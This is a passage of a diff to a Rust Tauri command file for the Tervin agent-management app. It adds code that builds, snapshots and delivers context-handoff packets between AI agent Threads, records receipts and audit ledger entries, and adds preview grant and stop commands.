+/// is not done unrecorded (044 D10, 034 FR-008). The socket puts each as a tool call; a shell line
+/// that starts with the same word is a shell line, whose approval stands unrecorded as any
+/// other's (#587).
+fn browse_approval(action: &str, kind: rules_engine::ActionKind) -> bool {
+    kind == rules_engine::ActionKind::ToolCall
+        && [crate::cli::VERB_BROWSER_ACT, crate::cli::VERB_BROWSER_READ]
+            .iter()
+            .any(|verb| action.starts_with(&format!("{verb} ")))
+}
+
+pub const BROWSE_NOT_RECORDED: &str =
+    "Tervin could not write your approval to the audit log, so the preview was not told.";
+
+#[tauri::command]
+pub async fn drive_grant(
+    state: State<'_, Arc<AppState>>,
+    preview_id: u64,
+    thread_id: String,
+) -> Result<crate::drive::PreviewRow> {
+    let state = Arc::clone(&state);
+    blocking(move || {
+        let running = thread_is_running(&state, &thread_id);
+        // A Thread this Tervin launched and is running: its name is Tervin's to give.
+        let name = state
+            .threads
+            .read()
+            .get(&ThreadId::from_external(thread_id.clone()))
+            .filter(|_| running)
+            .map(|thread| {
+                let short: String = thread_id.chars().take(8).collect();
+                format!("{} · Thread {short}", thread.identity.display_name)
+            })
+            .ok_or_else(|| CommandError::new("no_thread", "That Thread is not running."))?;
+        state
+            .previews
+            .grant_session(preview_id, &thread_id, &name)
+            .map_err(|e| CommandError::new("drive", e))
+    })
+    .await
+}
+
+/// The person's Stop in the main window: the session ends and the preview closes (D9).
+/// `drive.rs` records the end, and never holds Stop back for want of the row.
+#[tauri::command]
+pub fn drive_stop(state: State<'_, Arc<AppState>>, preview_id: u64) -> Result<()> {
+    state
+        .previews
+        .stop(preview_id, "the person, in the main window")
+        .map_err(|e| CommandError::new("drive", e))
 }
 
 #[derive(Debug, Serialize)]
@@ -4812,10 +9557,17 @@ pub struct ThreadInfo {
     pub permissions: agent_runtime::PermissionState,
     pub capabilities: tervin_core::Capabilities,
     pub diagnostics: Vec<agent_runtime::runtime::RuntimeDiagnostic>,
+    /// Where this Thread's edits go, as [`ThreadStartResponse::placement`] said it at launch.
+    pub placement: ThreadPlacement,
 }
 
 #[tauri::command]
 pub fn thread_info(state: State<'_, Arc<AppState>>, thread_id: String) -> Option<ThreadInfo> {
+    info_of_running_thread(&state, thread_id)
+}
+
+/// The body of [`thread_info`]. `pub` for the test of it, which has no Tauri state.
+pub fn info_of_running_thread(state: &AppState, thread_id: String) -> Option<ThreadInfo> {
     let id = ThreadId::from_external(thread_id.clone());
     let threads = state.threads.read();
     threads.get(&id).map(|t| ThreadInfo {
@@ -4829,21 +9581,78 @@ pub fn thread_info(state: State<'_, Arc<AppState>>, thread_id: String) -> Option
         permissions: t.session.permissions(),
         capabilities: t.session.capabilities(),
         diagnostics: t.session.diagnostics(),
+        placement: t.placement.clone(),
     })
 }
 
+/// A turn ended: where the Thread is a Grill, its answer's questions are filed and the card is told
+/// to draw itself again. A failure is said in the log and made good when the Spec is opened
+/// or Tervin starts.
+fn read_a_grill(
+    state: &AppState,
+    app: &tauri::AppHandle,
+    thread: &ThreadId,
+    payload: &tervin_core::EventPayload,
+) {
+    use tervin_core::{EventPayload, ThreadState};
+    let ended = matches!(
+        payload,
+        EventPayload::ThreadCompleted { .. }
+            | EventPayload::ThreadState {
+                state: ThreadState::Idle
+            }
+    );
+    let held = |t: &ThreadRuntime| Some(t.task_hold.as_ref()?.task.clone());
+    let Some(task) = ended
+        .then(|| state.threads.read().get(thread).and_then(held))
+        .flatten()
+    else {
+        return;
+    };
+    match crate::grill::finished(&state.work, &state.store, &task, thread) {
+        // One with no new question too: what it assumed is drawn beside the Spec.
+        Ok(_) => tell_the_card(state, app, thread),
+        Err(e) => tracing::warn!("could not read a Grill's questions: {}", e.message),
+    }
+}
+
+/// Say that what a Task's card proposes from may have changed, once it is written: the card is read
+/// from the record, and `thread://event` goes out before there is one.
+fn tell_the_card(state: &AppState, app: &tauri::AppHandle, thread: &ThreadId) {
+    let on_a_task = (state.threads.read().get(thread)).is_some_and(|t| t.task_hold.is_some());
+    if on_a_task {
+        let _ = app.emit("board://handoff", ());
+    }
+}
+
+/// Tells the windows that an event they were sent is not in the store, so the copy each holds is
+/// the only one and must not be left out of memory as something that can be read back.
+pub(crate) fn tell_unstored(app: &tauri::AppHandle, event: &tervin_core::TervinEvent) {
+    let _ = app.emit(
+        "thread://unstored",
+        serde_json::json!({ "threadId": event.thread_id, "eventId": event.id }),
+    );
+}
+
+/// A Thread's newest events, or with `before` the ones just older than that event (spec 037
+/// US9). `may_omit` is the window's, because only it knows which kinds its views derive from.
 #[tauri::command]
 pub async fn thread_events(
     state: State<'_, Arc<AppState>>,
     thread_id: String,
     limit: usize,
-) -> Result<Vec<tervin_core::TervinEvent>> {
+    may_omit: Vec<String>,
+    before: Option<String>,
+) -> Result<block_engine::ThreadPage> {
     let store = state.store.clone();
     let id = ThreadId::from_external(thread_id);
+    let limit = limit.min(5000);
     blocking(move || {
-        store
-            .thread_events(&id, limit.min(5000))
-            .map_err(CommandError::from)
+        match before {
+            Some(before) => store.thread_page_before(&id, &before, limit),
+            None => store.thread_page(&id, limit, &may_omit),
+        }
+        .map_err(CommandError::from)
     })
     .await
 }
@@ -4856,27 +9665,288 @@ pub async fn thread_events(
 pub async fn thread_handoff(
     state: State<'_, Arc<AppState>>,
     thread_id: String,
+    ask_of_next: Option<String>,
+    left_out: Option<Vec<String>>,
 ) -> Result<HandoffResponse> {
-    let store = state.store.clone();
+    let state = state.inner().clone();
     let id = ThreadId::from_external(thread_id);
+    let mut names = runtime_display_names(&state.agents.read());
+    // A running Thread by what it was started as: another agent can have its runtime id now (#133).
+    if let Some(running) = state.threads.read().get(&id) {
+        let started_as = running.identity.display_name.clone();
+        names.insert(running.runtime_id.clone(), started_as);
+    }
     blocking(move || {
-        // The whole stream: a partial one would produce a briefing that reads as
-        // complete.
-        let events = store.thread_events(&id, 50_000)?;
-        if events.is_empty() {
-            return Err(CommandError::new(
-                "no_events",
-                "This Thread has no recorded work to hand over.",
-            ));
-        }
-        let bundle = agent_runtime::ContextBundle::from_events(&events);
-        Ok(HandoffResponse {
-            prompt: bundle.to_prompt(),
-            summary: bundle.describe(),
-            bundle,
-        })
+        prepare_handoff_with(
+            &state.store,
+            &state.handoff_snapshots,
+            &id,
+            &names,
+            ask_of_next.as_deref(),
+            &left_out.unwrap_or_default(),
+        )
     })
     .await
+}
+
+/// How many of a Thread's events a packet is built from.
+///
+/// The whole stream in any Thread a person works in: a partial one produces a briefing that
+/// reads as complete, so a Thread longer than this says so in the packet rather than quietly
+/// handing over its oldest part.
+const HANDOFF_EVENT_LIMIT: usize = 50_000;
+
+/// A Thread's packet as text, marked as built at `built_at`. Called with the snapshots held: see
+/// [`prepare_handoff`].
+fn build_packet(
+    store: &block_engine::Store,
+    id: &ThreadId,
+    names: &std::collections::HashMap<String, String>,
+    ask_of_next: Option<&str>,
+    left_out: &[String],
+    built_at: tervin_core::Timestamp,
+) -> Result<(agent_runtime::ContextBundle, String)> {
+    let no_record = || {
+        CommandError::new(
+            "no_events",
+            "This Thread has no recorded work to hand over.",
+        )
+    };
+    if !store.thread_exists(id)? {
+        return Err(no_record());
+    }
+    // The page and the count from one hold of the connection: the packet is the record as it
+    // stood at that instant, and it names exactly what of that record it does not hold. An
+    // event recorded afterwards is after the packet; a Thread still working says so itself.
+    let (mut events, rows_read, stored) = store.thread_events_counted(id, HANDOFF_EVENT_LIMIT)?;
+    if events.is_empty() {
+        return Err(no_record());
+    }
+    for event in &mut events {
+        if let Some(name) = names.get(event.agent.runtime_id.as_str()) {
+            event.agent.display_name = name.clone();
+        }
+    }
+    let mut bundle = agent_runtime::ContextBundle::from_events(&events);
+    if let Some(ask) = ask_of_next {
+        bundle.ask_of_next = ask.trim().to_string();
+    }
+    // After the steps Tervin found in flight, which Stint's rule names first.
+    bundle.left_out.extend(
+        left_out
+            .iter()
+            .map(|line| line.trim())
+            .filter(|line| !line.is_empty())
+            .map(str::to_string),
+    );
+    let unreadable = rows_read - events.len();
+    let beyond = stored - rows_read;
+    for line in [
+        (unreadable > 0).then(|| format!("{unreadable} recorded events Tervin could not read")),
+        (beyond > 0).then(|| {
+            format!(
+                "{beyond} recorded events after the first {HANDOFF_EVENT_LIMIT}; this packet was \
+                 built from the oldest"
+            )
+        }),
+    ]
+    .into_iter()
+    .flatten()
+    {
+        bundle.omissions.push(line.clone());
+        bundle.cut.push(line);
+    }
+
+    let carried = bundle.carried_len();
+    if carried > agent_runtime::handoff::MAX_CARRIED_BRIEFING {
+        return Err(CommandError::new(
+            "carried_too_long",
+            format!(
+                "The earlier handoffs carried here are {carried} characters, more than a packet \
+                 holds. Nothing was sent; start the next agent from the task, or attach the \
+                 earlier packet as a file."
+            ),
+        ));
+    }
+
+    bundle.packet = Some(agent_runtime::handoff::PacketMark {
+        from_thread: id.clone(),
+        built_at,
+    });
+    bundle.fit();
+    let prompt = bundle.to_prompt();
+    Ok((bundle, prompt))
+}
+
+/// A packet a Task's handoff launch was previewed with (spec 012 US4). Kept with the retained
+/// preview rather than among the snapshots, whose eight places a form's previews would fill.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct TaskPacket {
+    pub from: ThreadId,
+    pub text: String,
+    pub built_at: tervin_core::Timestamp,
+}
+
+/// The packet of `from` for a Task's handoff. `earlier` is given back where the Thread's record
+/// still says the same: the time is in the text, and a preview read again must not change under
+/// the person reading it.
+pub fn task_packet(
+    store: &block_engine::Store,
+    snapshots: &crate::handoff_snapshots::HandoffSnapshots,
+    from: &ThreadId,
+    names: &std::collections::HashMap<String, String>,
+    earlier: Option<TaskPacket>,
+) -> Result<TaskPacket> {
+    let _held = snapshots.guard();
+    let build = |at| build_packet(store, from, names, None, &[], at).map(|(_, text)| text);
+    if let Some(earlier) = earlier.filter(|e| &e.from == from) {
+        if build(earlier.built_at)? == earlier.text {
+            return Ok(earlier);
+        }
+    }
+    let built_at = tervin_core::now();
+    Ok(TaskPacket {
+        from: from.clone(),
+        text: build(built_at)?,
+        built_at,
+    })
+}
+
+/// Send the prompt of a Task's handoff to the Thread just started for it: `text` is the whole of
+/// what the person read, `packet` where it came from. The receipt and the Run are
+/// [`deliver_handoff`]'s. A failure says what became of the new Thread, which holds the Task.
+pub async fn send_task_handoff(
+    state: &Arc<AppState>,
+    packet: &TaskPacket,
+    text: String,
+    to_thread: &ThreadId,
+    emit: impl Fn(&tervin_core::TervinEvent),
+) -> Result<HandoffSent> {
+    let unsent = |cause: &str| {
+        CommandError::new(
+            "handoff_not_sent",
+            format!(
+                "A new Thread is started for this Task, but nothing was sent to its agent: {cause}. \
+                 Give it its task from that Thread, or stop it."
+            ),
+        )
+    };
+    let snapshot =
+        crate::handoff_snapshots::Snapshot::new(packet.from.clone(), text.clone(), packet.built_at)
+            .map_err(|e| unsent(&format!("the system gave Tervin no random id ({e})")))?;
+    let id = snapshot.id.clone();
+    {
+        let mut held = state.handoff_snapshots.guard();
+        if !state.store.thread_exists(&packet.from)? {
+            return Err(unsent("the Thread it was built from was forgotten"));
+        }
+        held.insert(snapshot);
+    }
+    let Some(taken) = state.handoff_snapshots.take(&id) else {
+        return Err(unsent("the Thread it was built from was forgotten"));
+    };
+    let (session, identity) = state
+        .threads
+        .read()
+        .get(to_thread)
+        .map(|t| (t.session.clone(), t.identity.clone()))
+        .ok_or_else(|| unsent("the new Thread was stopped first"))?;
+    let (_gate, said) = crate::checkpoints::before_prompt_in_data(
+        state.git.clone(),
+        state.thread_worktree(to_thread).map(|w| w.path),
+        to_thread.as_str().to_string(),
+        text.clone(),
+    )
+    .await;
+    if let Some(said) = said {
+        crate::checkpoints::refused(&said);
+    }
+    // Again after the checkpoint, which takes time: retention and another Tervin forget a Thread
+    // without the lock this is sent under.
+    if taken.forgotten() || !state.store.thread_exists(&packet.from)? {
+        return Err(unsent("the Thread it was built from was forgotten"));
+    }
+    let delivered = deliver_handoff(&state.store, taken, &session, to_thread, identity, text)
+        .await
+        .map_err(|e| {
+            tracing::warn!("a Task's handoff was not delivered: {}", e.message);
+            if e.code == "handoff_possibly_sent" {
+                return CommandError::new(
+                    &e.code,
+                    "A new Thread is started for this Task, but the send to its agent failed partway, \
+                     so Tervin cannot say whether it received the handoff. Read its Thread \
+                     before you send anything more, or stop it.",
+                );
+            }
+            unsent("the agent did not take it")
+        })?;
+    if let Some(receipt) = &delivered.receipt {
+        emit(receipt);
+    }
+    Ok(delivered.sent)
+}
+
+/// Build a packet from a Thread and keep it as a snapshot, the body of `thread_handoff`.
+///
+/// Everything from the read of the Thread to the insert of its snapshot happens while holding
+/// the snapshots, which every deletion of a Thread's record also holds, so a packet is never
+/// kept for a Thread that has been forgotten. The Thread must have its row as well as events:
+/// another Tervin on this database does not know this one forgot a Thread, and its agent can
+/// still append events for it, which prove nothing about the record the person asked to delete.
+///
+/// `names` is [`runtime_display_names`]: a stored event keeps only its runtime's id, and a
+/// packet that called the agent "claude-code" would name it as nothing calls itself.
+pub fn prepare_handoff(
+    store: &block_engine::Store,
+    snapshots: &crate::handoff_snapshots::HandoffSnapshots,
+    id: &ThreadId,
+    names: &std::collections::HashMap<String, String>,
+) -> Result<HandoffResponse> {
+    prepare_handoff_with(store, snapshots, id, names, None, &[])
+}
+
+/// [`prepare_handoff`] with the person's ask of the next agent, in place of the one Tervin
+/// proposes, and lines they typed for `## Left out`.
+pub fn prepare_handoff_with(
+    store: &block_engine::Store,
+    snapshots: &crate::handoff_snapshots::HandoffSnapshots,
+    id: &ThreadId,
+    names: &std::collections::HashMap<String, String>,
+    ask_of_next: Option<&str>,
+    left_out: &[String],
+) -> Result<HandoffResponse> {
+    if ask_of_next.is_some_and(|ask| {
+        ask.trim().is_empty() || ask.chars().count() > agent_runtime::handoff::MAX_ASK
+    }) {
+        return Err(CommandError::new(
+            "packet_blank_ask",
+            "Write one instruction for the next agent.",
+        ));
+    }
+    let mut held = snapshots.guard();
+    let built_at = tervin_core::now();
+    let (bundle, prompt) = build_packet(store, id, names, ask_of_next, left_out, built_at)?;
+    let snapshot = crate::handoff_snapshots::Snapshot::new(id.clone(), prompt.clone(), built_at)
+        .map_err(|e| {
+            CommandError::new(
+                "no_random_id",
+                format!(
+                    "Tervin could not get a random id for this packet from the operating \
+                     system ({e}), so it kept nothing. Nothing was sent."
+                ),
+            )
+        })?;
+    let snapshot_id = snapshot.id.clone();
+    held.insert(snapshot);
+    Ok(HandoffResponse {
+        summary: bundle.describe(),
+        snapshot_id,
+        cut: bundle.cut.clone(),
+        tokens_estimate: bundle.tokens_estimate,
+        over_ceiling_by: bundle.over_ceiling_by,
+        prompt,
+        bundle,
+    })
 }
 
 #[derive(Debug, Serialize)]
@@ -4886,6 +9956,507 @@ pub struct HandoffResponse {
     /// One line for the UI.
     pub summary: String,
     pub bundle: agent_runtime::ContextBundle,
+    /// The id the send names this packet by. Single use, and gone when its Thread is.
+    pub snapshot_id: String,
+    /// What of this Thread's recorded events the packet left out, in the words `## Not included`
+    /// uses; that section also states what no packet ever holds, which is not listed here.
+    pub cut: Vec<String>,
+    /// `ceil(characters / 4)` of `prompt`.
+    pub tokens_estimate: usize,
+    /// Set when the parts that are never cut are over the ceiling on their own.
+    pub over_ceiling_by: Option<usize>,
+}
+
+/// Who receives a handoff: a Thread started for it, or one already running.
+#[derive(Debug, Deserialize)]
+#[serde(tag = "kind", rename_all = "snake_case")]
+pub enum HandoffTarget {
+    Launch {
+        profile_id: Option<String>,
+        cwd: Option<String>,
+        model: Option<String>,
+        effort: Option<String>,
+        permission_mode: Option<String>,
+        #[serde(default)]
+        share_worktree: bool,
+    },
+    Thread {
+        thread_id: String,
+    },
+}
+
+/// A handoff that left.
+#[derive(Debug, Serialize)]
+pub struct HandoffSent {
+    pub thread_id: String,
+    pub prompt_event_id: String,
+    /// True when the bytes were handed to the runtime's transport. False for a prompt the
+    /// runtime only queued (the local adapter), which Tervin cannot confirm arrived; no
+    /// receipt is written for it.
+    pub handed_over: bool,
+    /// The host's own comparison of the bytes sent with the packet it prepared.
+    pub edited: bool,
+    pub tokens_estimate: usize,
+    /// Set when the bytes were handed over but Tervin could not save the receipt saying so:
+    /// the delivery happened, and the record of it did not.
+    pub receipt_problem: Option<String>,
+}
+
+/// What [`deliver_handoff`] did, for the command to answer with and emit.
+pub struct HandoffDelivered {
+    pub sent: HandoffSent,
+    /// Written to the store already; the command also emits it to the window.
+    pub receipt: Option<tervin_core::TervinEvent>,
+}
+
+/// Send a prepared packet, exactly as shown and edited, as a new or running Thread's prompt.
+///
+/// No attachments, no `@path` expansion, no trimming: `text` goes to `send_input` as it came,
+/// which is why this does not go through `thread_send`. The packet is named by the id Tervin
+/// issued and nothing else; whether it was edited is measured here. A receipt is written only
+/// when the bytes were handed over, and the packet goes back only when nothing was sent and its
+/// Thread was not forgotten meanwhile.
+#[tauri::command]
+pub async fn thread_handoff_send(
+    state: State<'_, Arc<AppState>>,
+    app: AppHandle,
+    snapshot_id: String,
+    text: String,
+    target: HandoffTarget,
+) -> Result<HandoffSent> {
+    let state = state.inner();
+    send_handoff(
+        state,
+        snapshot_id,
+        text,
+        target,
+        // Announced whatever the send does next: a Thread started for a packet that then
+        // fails to go must still be visible, to be used or stopped.
+        |resolved, request| async {
+            launch_thread(state, &app, resolved, request, None, true)
+                .await
+                .map(|started| started.thread_id)
+        },
+        |receipt| {
+            let _ = app.emit("thread://event", receipt);
+        },
+    )
+    .await
+}
+
+/// The body of [`thread_handoff_send`], with the two things that need a window passed in: how
+/// a Thread is launched and registered, and how a receipt reaches the timeline. Tests drive it
+/// with an `AppState` of their own and a launcher that starts a real agent.
+pub async fn send_handoff<L, F>(
+    state: &Arc<AppState>,
+    snapshot_id: String,
+    text: String,
+    target: HandoffTarget,
+    launch: L,
+    emit: impl Fn(&tervin_core::TervinEvent),
+) -> Result<HandoffSent>
+where
+    L: FnOnce(ResolvedLaunch, ThreadStartRequest) -> F,
+    // The launched Thread's id, once it is registered in `state.threads`.
+    F: std::future::Future<Output = Result<String>>,
+{
+    // Refusals that touch nothing come first; the packet is not taken for them.
+    enum Ready {
+        Launch(ResolvedLaunch, Box<ThreadStartRequest>),
+        Running(
+            ThreadId,
+            Arc<dyn agent_runtime::AgentSession>,
+            tervin_core::AgentIdentity,
+        ),
+    }
+    let ready = match target {
+        HandoffTarget::Launch {
+            profile_id,
+            cwd,
+            model,
+            effort,
+            permission_mode,
+            share_worktree,
+        } => {
+            let resolved = resolve_launch(
+                state,
+                profile_id.as_deref(),
+                model.as_deref(),
+                effort.as_deref(),
+            )?;
+            Ready::Launch(
+                resolved,
+                Box::new(ThreadStartRequest {
+                    profile_id,
+                    cwd,
+                    prompt: String::new(),
+                    attachments: Vec::new(),
+                    model,
+                    effort,
+                    permission_mode,
+                    task_title: None,
+                    resume_id: None,
+                    share_worktree,
+                    trigger_match: None,
+                    read_only: false,
+                }),
+            )
+        }
+        HandoffTarget::Thread { thread_id } => {
+            let id = ThreadId::from_external(thread_id);
+            crate::work::judge::refuse_more(&id)?;
+            crate::clarify::refuse_more(&id)?;
+            let (session, identity) = state
+                .threads
+                .read()
+                .get(&id)
+                .map(|t| (t.session.clone(), t.identity.clone()))
+                .ok_or_else(|| CommandError::new("no_thread", "That Thread is not running."))?;
+            if !session.accepts_input() || session.turn_active() {
+                return Err(CommandError::new(
+                    "handoff_busy",
+                    "That Thread is busy or has ended; nothing was sent.",
+                ));
+            }
+            Ready::Running(id, session, identity)
+        }
+    };
+
+    let Some(taken) = state.handoff_snapshots.take(&snapshot_id) else {
+        return Err(CommandError::new(
+            "handoff_expired",
+            "This packet is no longer prepared: it was sent, replaced by newer ones, or its \
+             Thread was forgotten. Nothing was sent; prepare it again.",
+        ));
+    };
+
+    let (to_thread, session, identity, launched) = match ready {
+        Ready::Launch(resolved, mut request) => {
+            let identity = resolved.runtime.identity();
+            let source = state
+                .store
+                .get_thread(&taken.snapshot().from_thread)
+                .ok()
+                .flatten()
+                .map(|t| t.task_title)
+                .filter(|t| !t.trim().is_empty())
+                .unwrap_or_else(|| "an earlier Thread".to_string());
+            request.task_title = Some(format!("Handoff from {source}"));
+            let started = match launch(resolved, *request).await {
+                Ok(started) => started,
+                Err(e) => {
+                    let kept = taken.put_back();
+                    return Err(not_sent(&e.message, kept));
+                }
+            };
+            let session = match session_for(state, &started) {
+                Ok(session) => session,
+                Err(_) => {
+                    let kept = taken.put_back();
+                    return Err(not_sent(
+                        "the new Thread was stopped before the packet was sent to it",
+                        kept,
+                    ));
+                }
+            };
+            (ThreadId::from_external(started), session, identity, true)
+        }
+        Ready::Running(id, session, identity) => (id, session, identity, false),
+    };
+
+    // Before the checkpoint's own lock, as a verdict takes the two. The launch above can take a
+    // while, and the person can forget the source Thread meanwhile: a forget takes this lock too,
+    // so it lands before the reading below or after the send.
+    let _ordered = state.verdicts.lock().await;
+    // A packet is a prompt like any other: checkpointed first, and held until it is sent.
+    let (_gate, said) = crate::checkpoints::before_prompt_in_data(
+        state.git.clone(),
+        state.thread_worktree(&to_thread).map(|w| w.path),
+        to_thread.as_str().to_string(),
+        text.clone(),
+    )
+    .await;
+    if let Some(said) = said {
+        crate::checkpoints::refused(&said);
+    }
+    if taken.forgotten() {
+        let mut e = not_sent("its Thread was forgotten first", taken.put_back());
+        if launched {
+            e.message
+                .push_str(" A new Thread was started for it, and nothing was sent to it.");
+        }
+        return Err(e);
+    }
+    // Before the send, not after: a Task's old check results are not about the new work
+    // (#702), and a send that fails or may have gone must not leave them standing, nor may a
+    // clear that lands late erase the new turn's checks.
+    crate::gates::thread_sent(state, &to_thread);
+    let delivered = deliver_handoff(&state.store, taken, &session, &to_thread, identity, text)
+        .await
+        .map_err(|mut e| {
+            // Said only where it is known: after "nothing was sent", the new Thread holds no
+            // packet; after "possibly sent", it may.
+            if launched {
+                e.message.push_str(if e.code == "handoff_not_sent" {
+                    " A new Thread was started for it, and nothing was sent to it."
+                } else {
+                    " A new Thread was started for it."
+                });
+            }
+            e
+        })?;
+    if let Some(receipt) = &delivered.receipt {
+        emit(receipt);
+    }
+    Ok(delivered.sent)
+}
+
+fn not_sent(cause: &str, kept: bool) -> CommandError {
+    CommandError::new(
+        // Two codes, so a window can tell "send again" from "prepare again" without reading
+        // the sentence.
+        if kept {
+            "handoff_not_sent"
+        } else {
+            "handoff_forgotten"
+        },
+        if kept {
+            format!("Nothing was sent: {cause}. The packet is still prepared.")
+        } else {
+            format!(
+                "Nothing was sent: {cause}. The packet went with its Thread, which was forgotten \
+                 meanwhile; prepare it again."
+            )
+        },
+    )
+}
+
+/// Steps after the packet is taken and the receiving session exists: the send, the receipt,
+/// and the packet's fate. Free of the window so it can be driven against a real pipe.
+pub async fn deliver_handoff(
+    store: &block_engine::Store,
+    taken: crate::handoff_snapshots::Taken<'_>,
+    session: &Arc<dyn agent_runtime::AgentSession>,
+    to_thread: &ThreadId,
+    identity: tervin_core::AgentIdentity,
+    text: String,
+) -> Result<HandoffDelivered> {
+    let edited = crate::handoff_snapshots::sha256_hex(&text) != taken.snapshot().sha256;
+    let built_at = taken.snapshot().built_at;
+    // Read before `spend` consumes the snapshot: the receipt's source is the host's record of
+    // where the packet was built, and nothing the window sent.
+    let from_thread = taken.snapshot().from_thread.clone();
+    let tokens_estimate = text
+        .chars()
+        .count()
+        .div_ceil(agent_runtime::handoff::CHARS_PER_TOKEN);
+    let sent_sha256 = crate::handoff_snapshots::sha256_hex(&text);
+    let to_runtime = identity.display_name.clone();
+    match session.send_input(text, Vec::new()).await {
+        Ok(sent) => {
+            taken.spend();
+            let mut receipt_problem = None;
+            if sent.handed_over {
+                if let Err(e) = record_handoff_run(
+                    store,
+                    &from_thread,
+                    to_thread,
+                    &sent.prompt_event,
+                    &to_runtime,
+                    &sent_sha256,
+                    edited,
+                    built_at,
+                ) {
+                    receipt_problem = Some(format!(
+                        "The packet was handed over, but Tervin could not write it to the ledger \
+                         ({e})."
+                    ));
+                }
+            }
+            let receipt = if sent.handed_over {
+                let event = handoff_receipt(
+                    identity,
+                    to_thread.clone(),
+                    HandedOver {
+                        prompt_event_id: sent.prompt_event.clone(),
+                        edited,
+                        snapshot_built_at: built_at,
+                        from_thread,
+                    },
+                );
+                match store.append_event(&event, None) {
+                    Ok(()) => Some(event),
+                    Err(e) => {
+                        let said = format!(
+                            "The packet was handed over, but Tervin could not save the record of \
+                             it ({e}), so this Thread will not show it as a packet Tervin built."
+                        );
+                        receipt_problem = Some(match receipt_problem.take() {
+                            Some(earlier) => format!("{earlier} {said}"),
+                            None => said,
+                        });
+                        None
+                    }
+                }
+            } else {
+                None
+            };
+            Ok(HandoffDelivered {
+                sent: HandoffSent {
+                    thread_id: to_thread.to_string(),
+                    prompt_event_id: sent.prompt_event.to_string(),
+                    handed_over: sent.handed_over,
+                    edited,
+                    tokens_estimate,
+                    receipt_problem,
+                },
+                receipt,
+            })
+        }
+        Err(e) => {
+            let cause = e.cause().to_string();
+            match &e {
+                agent_runtime::runtime::RuntimeError::Dispatch {
+                    reached: agent_runtime::Reached::NotSent,
+                    ..
+                } => {
+                    let kept = taken.put_back();
+                    Err(not_sent(&cause, kept))
+                }
+                // Possibly sent, and anything unclassified with it: when in doubt, it may
+                // have gone, so the packet is spent and nothing claims it arrived.
+                _ => {
+                    taken.spend();
+                    Err(CommandError::new(
+                        "handoff_possibly_sent",
+                        format!(
+                            "The send failed partway ({cause}); Tervin cannot say whether the \
+                             agent received the packet. Prepare it again to resend."
+                        ),
+                    ))
+                }
+            }
+        }
+    }
+}
+
+/// What a receipt says of the packet, by the names a handoff's Run holds the same facts under.
+#[derive(Deserialize)]
+struct HandedOver {
+    prompt_event_id: tervin_core::EventId,
+    edited: bool,
+    snapshot_built_at: tervin_core::Timestamp,
+    from_thread: ThreadId,
+}
+
+/// The receipt of a packet handed to `to`. Its id is made from the prompt's, so the one written
+/// with the send and one written again from the ledger are the same row, whichever comes first.
+fn handoff_receipt(
+    identity: tervin_core::AgentIdentity,
+    to: ThreadId,
+    handed: HandedOver,
+) -> tervin_core::TervinEvent {
+    let id = format!("{}_receipt", handed.prompt_event_id);
+    let mut event = tervin_core::TervinEvent::new(
+        identity,
+        "Tervin handed over a packet it built".to_string(),
+        tervin_core::EventPayload::HandoffReceived {
+            prompt_event_id: handed.prompt_event_id,
+            edited: handed.edited,
+            snapshot_built_at: handed.snapshot_built_at,
+            from_thread: Some(handed.from_thread),
+        },
+    )
+    .with_thread(to);
+    event.id = tervin_core::EventId::from_external(id);
+    event
+}
+
+/// Write each receipt a handoff's Run has and its Thread has not: [`deliver_handoff`] writes the
+/// Run first, and a Tervin that ended there, or could not write the second, left only that. Run at
+/// start, after retention. A Run from before it held `snapshot_built_at` is left as it is, since
+/// nothing else says when its packet was built. Answers how many it wrote.
+pub fn restore_handoff_receipts(store: &block_engine::Store) -> Result<usize> {
+    Ok(store.restore_receipts(|run, to| {
+        let handed = serde_json::from_str(&run.intent).ok()?;
+        let mut receipt = handoff_receipt(to.agent, to.id, handed);
+        receipt.ts = run.ended_at;
+        Some(receipt)
+    })?)
+}
+
+/// The ninth moment in `ledger.rs`'s header: a packet a person sent reached an agent. Written
+/// only once the adapter handed the bytes over, as the receipt is, and filed under the receiving
+/// Thread, whose events hold the receipt the trace draws.
+#[allow(
+    clippy::too_many_arguments,
+    reason = "each is one fact of the row, and its one caller has them apart"
+)]
+fn record_handoff_run(
+    store: &block_engine::Store,
+    from_thread: &ThreadId,
+    to_thread: &ThreadId,
+    prompt_event: &tervin_core::EventId,
+    to_runtime: &str,
+    sent_sha256: &str,
+    edited: bool,
+    built_at: tervin_core::Timestamp,
+) -> std::result::Result<(), String> {
+    use block_engine::run::{Actor, Gate, Outcome, Run};
+    let at = tervin_core::now();
+    let from = store.get_thread(from_thread).ok().flatten();
+    let to = store.get_thread(to_thread).ok().flatten();
+    let role = |t: &Option<tervin_core::thread::Thread>| {
+        t.as_ref()
+            .and_then(|t| t.role.as_ref())
+            .map(|r| r.name.clone())
+    };
+    let intent = serde_json::json!({
+        "kind": "handoff",
+        "from_thread": from_thread,
+        "to_thread": to_thread,
+        // The prompt the receipt names: a Thread given several packets has a receipt for each,
+        // and a trace draws each one's row from its own Run.
+        "prompt_event_id": prompt_event,
+        "bundle_sha256": sent_sha256,
+        "edited": edited,
+        // For the receipt, should it have to be written again from this row.
+        "snapshot_built_at": built_at,
+        "from_runtime": from.as_ref().map(|t| t.agent.display_name.clone()),
+        "to_runtime": to_runtime,
+        "from_role": role(&from),
+        "to_role": role(&to),
+    })
+    .to_string();
+    let run = Run {
+        id: tervin_core::RunId::new(),
+        parent_id: None,
+        // The person who pressed Launch or Send in the handoff window.
+        actor: Actor::Human,
+        intent,
+        cwd: to.as_ref().map(|t| t.cwd.clone()).unwrap_or_default(),
+        repo_root: None,
+        worktree: None,
+        branch: None,
+        // The moment the bytes were handed over, which is the outcome this row records.
+        started_at: at,
+        ended_at: at,
+        exit_code: None,
+        outcome: Outcome::Ok,
+        // No rule is asked about a person's own press.
+        gate: Gate::Ungated,
+        thread_id: Some(to_thread.clone()),
+        block_id: None,
+        cost_json: None,
+        task_id: None,
+        spec_hash: None,
+        role_id: None,
+        role_name: None,
+    };
+    store
+        .append_run(&run)
+        .map(|_| ())
+        .map_err(|e| e.to_string())
 }
 
 /// Search past prompts and agent replies.
@@ -4917,7 +10488,7 @@ pub struct RetentionInfo {
 #[tauri::command]
 pub fn history_retention(state: State<'_, Arc<AppState>>) -> Result<RetentionInfo> {
     Ok(RetentionInfo {
-        days: state.retention_days(),
+        days: state.read_retention_days().map_err(CommandError::from)?,
         default_days: crate::state::DEFAULT_RETENTION_DAYS,
     })
 }
@@ -4936,12 +10507,12 @@ pub fn history_retention(state: State<'_, Arc<AppState>>) -> Result<RetentionInf
 pub async fn ledger_recent(
